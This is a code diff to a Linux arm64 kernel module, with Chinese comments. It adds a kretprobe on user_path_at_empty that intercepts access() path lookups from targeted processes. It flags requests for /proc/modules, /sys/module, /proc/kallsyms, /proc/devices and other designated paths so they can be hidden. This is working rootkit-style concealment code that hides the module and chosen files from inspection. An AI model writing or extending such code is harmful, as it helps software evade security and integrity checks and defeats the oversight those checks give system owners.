@@ -1831,6 +1831,48 @@ static int rt_ent_execve(struct kretprobe_instance *ri, struct pt_regs *regs)
  *   （vfs_statx / do_faccessat 的 x1 是用户态 char*，在 kprobe 里
  *    strncpy_from_user 会缺页失败，所以之前 stat/access 拦不住）
  */
+/*
+ * ★ 2026-12-25 加：user_path_at_empty —— access() 的真正入口
+ *
+ *   实测（反汇编 __arm64_sys_faccessat 确认）：
+ *     6.1 arm64 的 faccessat 不走 do_faccessat，
+ *     而是 __arm64_sys_faccessat → user_path_at_empty → strncpy_from_user → 自己 lookup。
+ *
+ *   签名：int user_path_at_empty(int dfd, const char __user *name,
+ *                                unsigned flags, struct path *path, int *empty)
+ *     x1 = const char __user *name   ← 用户指针
+ *
+ *   在 kprobe 上下文里 strncpy_from_user 会缺页（和 vfs_statx 一个毛病），
+ *   所以用 copy_from_user_nofault（已导出，kprobe-safe）来读。
+ *   x1 读不到就跳过（不影响正常流程）。
+ */
+static int rt_ent_upath(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
+	char *buf;
+
+	__sync_fetch_and_add(&g_pcnt[7], 1);
+
+	d->hit = 0;
+	if (!g_hide_on || !rt_is_target())
+		return 0;
+
+	buf = RT_BUF();
+	if (copy_from_user_nofault(buf, (const void __user *)regs->regs[1], 255)) {
+		return 0;
+	}
+	buf[255] = 0;
+
+	if (strstr(buf, "/proc/modules")  ||
+	    strstr(buf, "/sys/module")    ||
+	    strstr(buf, "/proc/kallsyms") ||
+	    strstr(buf, "/proc/devices")  ||
+	    rt_path_hidden(buf))
+		d->hit = 1;
+
+	return 0;
+}
+
 static int rt_ent_flookup(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
@@ -1931,6 +1973,14 @@ static struct kretprobe g_kr_flookup = {
 	.maxactive      = 64,
 };
 
+static struct kretprobe g_kr_upath = {
+	.kp.symbol_name = "user_path_at_empty",
+	.entry_handler  = rt_ent_upath,
+	.handler        = rt_kret_hidden,
+	.data_size      = sizeof(struct rt_kret_data),
+	.maxactive      = 64,
+};
+
 static struct kretprobe *g_kr_list[] = {
 	&g_kr_filp_open,
 	&g_kr_faccessat,
@@ -1939,6 +1989,7 @@ static struct kretprobe *g_kr_list[] = {
 	&g_kr_execve,
 	&g_kr_statfs,
 	&g_kr_flookup,
+	&g_kr_upath,
 };
 
 #define RT_KR_NUM  (int)(sizeof(g_kr_list) / sizeof(g_kr_list[0]))
